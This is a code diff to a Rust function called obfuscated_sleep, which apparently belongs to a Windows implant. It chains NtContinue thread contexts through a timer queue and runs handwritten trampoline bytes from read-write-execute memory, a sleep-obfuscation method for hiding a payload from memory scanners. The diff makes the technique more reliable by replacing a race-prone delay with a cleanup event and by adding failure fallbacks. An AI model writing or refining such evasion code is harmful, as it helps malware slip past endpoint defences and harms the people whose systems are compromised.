@@ -51,6 +51,9 @@ pub fn obfuscated_sleep(duration: Duration) {
 
         // Use MANUAL RESET event (true) so ALL threads wake up when signaled
         let h_event = create_event_w(std::ptr::null_mut(), BOOLEAN(1), BOOLEAN(0), std::ptr::null());
+        // Second event: signaled by Context 3 after the worker thread context is fully restored.
+        // This replaces the fragile 500ms sleep with deterministic synchronization.
+        let h_cleanup_event = create_event_w(std::ptr::null_mut(), BOOLEAN(1), BOOLEAN(0), std::ptr::null());
         let h_timer_queue = create_timer_queue();
 
         // Get payload base and size
@@ -64,10 +67,16 @@ pub fn obfuscated_sleep(duration: Duration) {
         // We need an event to wait on
         // ---------------------------------------------------------
         // Build the ROP Chains in the Context Structures
+        // Now uses 4 contexts:
+        //   0: WaitForSingleObject (sleep)
+        //   1: SetEvent (wake main thread)
+        //   2: Restore original worker context via NtContinue
+        //   3: SetEvent (signal cleanup — tells main thread it's safe to free memory)
         struct ObfVars {
-            contexts: [CONTEXT; 7],
+            contexts: [CONTEXT; 8],
             sleep_time_ms: u32,
             h_event: HANDLE,
+            h_cleanup_event: HANDLE,
             wait_for_single_object_addr: u64,
             set_event_addr: u64,
             rtl_exit_user_thread_addr: u64,
@@ -89,6 +98,7 @@ pub fn obfuscated_sleep(duration: Duration) {
         
         obf_vars.sleep_time_ms = sleep_time_ms;
         obf_vars.h_event = h_event;
+        obf_vars.h_cleanup_event = h_cleanup_event;
         obf_vars.wait_for_single_object_addr = wait_for_single_object_addr as u64;
         obf_vars.set_event_addr = set_event_addr as u64;
         obf_vars.rtl_exit_user_thread_addr = rtl_exit_user_thread_addr as u64;
@@ -120,11 +130,20 @@ pub fn obfuscated_sleep(duration: Duration) {
             windows::Win32::System::Memory::PAGE_EXECUTE_READWRITE,
         );
 
+        if shellcode_addr.is_null() {
+            tracing::error!("obfuscated_sleep: VirtualAlloc for shellcode failed, falling back to plain sleep");
+            std::alloc::dealloc(obf_vars_ptr as *mut u8, layout);
+            let _ = CloseHandle(h_event);
+            let _ = CloseHandle(h_cleanup_event);
+            std::thread::sleep(duration);
+            return;
+        }
+
         obf_vars.trampoline_base = shellcode_addr as u64;
 
-        // Build 2 trampolines
+        // Build 3 trampolines (for contexts 1, 2, 3)
         let mut shellcode: Vec<u8> = vec![];
-        for i in 1..=2 {
+        for i in 1..=3 {
             shellcode.extend_from_slice(&[0x48, 0xB9]);
             let context_ptr = &mut obf_vars.contexts[i] as *mut _ as u64;
             shellcode.extend_from_slice(&context_ptr.to_le_bytes());
@@ -156,7 +175,7 @@ pub fn obfuscated_sleep(duration: Duration) {
             }
             obf_vars.restored = true;
             
-            for i in 0..3 {
+            for i in 0..4 {
                 obf_vars.contexts[i] = original_context;
                 obf_vars.contexts[i].ContextFlags = windows::Win32::System::Diagnostics::Debug::CONTEXT_FLAGS(0x10000b);
 
@@ -177,12 +196,17 @@ pub fn obfuscated_sleep(duration: Duration) {
             obf_vars.contexts[0].Rcx = 0xFFFFFFFFFFFFFFFF;
             obf_vars.contexts[0].Rdx = obf_vars.sleep_time_ms as u64;
 
-            // Context 1: SetEvent
+            // Context 1: SetEvent (wake main thread — tells it sleep is done)
             obf_vars.contexts[1].Rip = obf_vars.set_event_addr;
             obf_vars.contexts[1].Rcx = obf_vars.h_event.0 as u64;
 
             // Context 2: Cleanly restore original thread pool worker context
             obf_vars.contexts[2] = original_context;
+
+            // Context 3: SetEvent (signal cleanup — tells main thread the worker context
+            // is fully restored and it is now safe to free shellcode + obf_vars memory)
+            obf_vars.contexts[3].Rip = obf_vars.set_event_addr;
+            obf_vars.contexts[3].Rcx = obf_vars.h_cleanup_event.0 as u64;
             
             // Kick off the ROP chain!
             let nt_continue: unsafe extern "system" fn(*mut CONTEXT, BOOLEAN) = std::mem::transmute(obf_vars.nt_continue_addr);
@@ -193,7 +217,7 @@ pub fn obfuscated_sleep(duration: Duration) {
         let flags = windows::Win32::System::Threading::WORKER_THREAD_FLAGS(0); // Standard worker thread
         
         let mut timer_handle = HANDLE(0);
-        windows::Win32::System::Threading::CreateTimerQueueTimer(
+        let timer_result = windows::Win32::System::Threading::CreateTimerQueueTimer(
             &mut timer_handle, 
             h_timer_queue, 
             Some(timer_callback), 
@@ -201,23 +225,31 @@ pub fn obfuscated_sleep(duration: Duration) {
             100, 
             0, 
             flags
-        ).unwrap();
+        );
+
+        if timer_result.is_err() {
+            tracing::error!("obfuscated_sleep: CreateTimerQueueTimer failed, falling back to plain sleep");
+            let _ = windows::Win32::System::Memory::VirtualFree(shellcode_addr, 0, windows::Win32::System::Memory::MEM_RELEASE);
+            std::alloc::dealloc(obf_vars_ptr as *mut u8, layout);
+            let _ = CloseHandle(h_event);
+            let _ = CloseHandle(h_cleanup_event);
+            let _ = windows::Win32::System::Threading::DeleteTimerQueueEx(h_timer_queue, INVALID_HANDLE_VALUE);
+            std::thread::sleep(duration);
+            return;
+        }
         
         WaitForSingleObject(h_event, windows::Win32::System::Threading::INFINITE);
         
+        // Wait for Context 3 to signal that the worker thread context is fully restored.
+        // This replaces the old fragile 500ms blind sleep with deterministic synchronization.
+        // Use a 2-second safety timeout to prevent deadlock if something goes wrong.
+        WaitForSingleObject(h_cleanup_event, 2000);
+
         let _ = windows::Win32::System::Threading::DeleteTimerQueueEx(h_timer_queue, INVALID_HANDLE_VALUE);
         let _ = CloseHandle(h_event);
+        let _ = CloseHandle(h_cleanup_event);
         
-        // SAFETY: There is an inherent race condition here. After WaitForSingleObject returns
-        // (triggered by Context 1's SetEvent), the timer queue worker thread is still executing
-        // Context 2's NtContinue to restore the original thread pool context. If we free the
-        // shellcode or obf_vars memory while the worker is still reading from it, we get a
-        // Use-After-Free crash. 500ms provides a generous margin for the NtContinue + context
-        // restore to complete. A tighter approach would be to add a second synchronization
-        // event that the final trampoline signals after context restoration.
-        std::thread::sleep(Duration::from_millis(500));
-        
-        windows::Win32::System::Memory::VirtualFree(shellcode_addr, 0, windows::Win32::System::Memory::MEM_RELEASE).unwrap();
+        let _ = windows::Win32::System::Memory::VirtualFree(shellcode_addr, 0, windows::Win32::System::Memory::MEM_RELEASE);
         std::alloc::dealloc(obf_vars_ptr as *mut u8, layout);
     }
 }
